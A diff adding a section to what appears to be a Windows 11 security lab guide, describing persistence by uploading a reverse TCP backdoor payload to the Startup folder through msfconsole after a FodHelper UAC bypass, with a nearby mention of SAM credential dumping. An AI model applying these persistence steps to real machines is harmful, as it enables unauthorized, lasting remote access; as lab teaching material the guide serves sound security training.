@@ -356,3 +356,20 @@ lsa_dump_sam
 
 # Login Windows by Admin account with new password. Remember change the password back for next lab task.
 ```
+
+## Maintain Persistence by Abusing Boot or Logon Autostart Execution
+
+```bash
+# Follow "General step: Create reverse TCP backdoor" and deploy malicious file called "exploit.exe".
+
+# Follow "General step: Bypass Windows UAC protection via the FodHelper Registry Key"
+
+# Follow "General step: Create reverse TCP backdoor" and deploy malicious file called "backdoor.exe" with "lport=8080".
+# Do not login Windows 11 and download/run "payload.exe". Upload "payload.exe" to Windows startup folder by "upload" command
+# in this msfconsole.
+cd “C:\\ProgramData\\Start Menu\\Programs\\Startup”
+pwd
+upload /home/attacker/payload.exe
+
+# Switch to Windows 11 and reboot. This backdoor will be reconnected every time when Windows 11 was rebooted.
+```
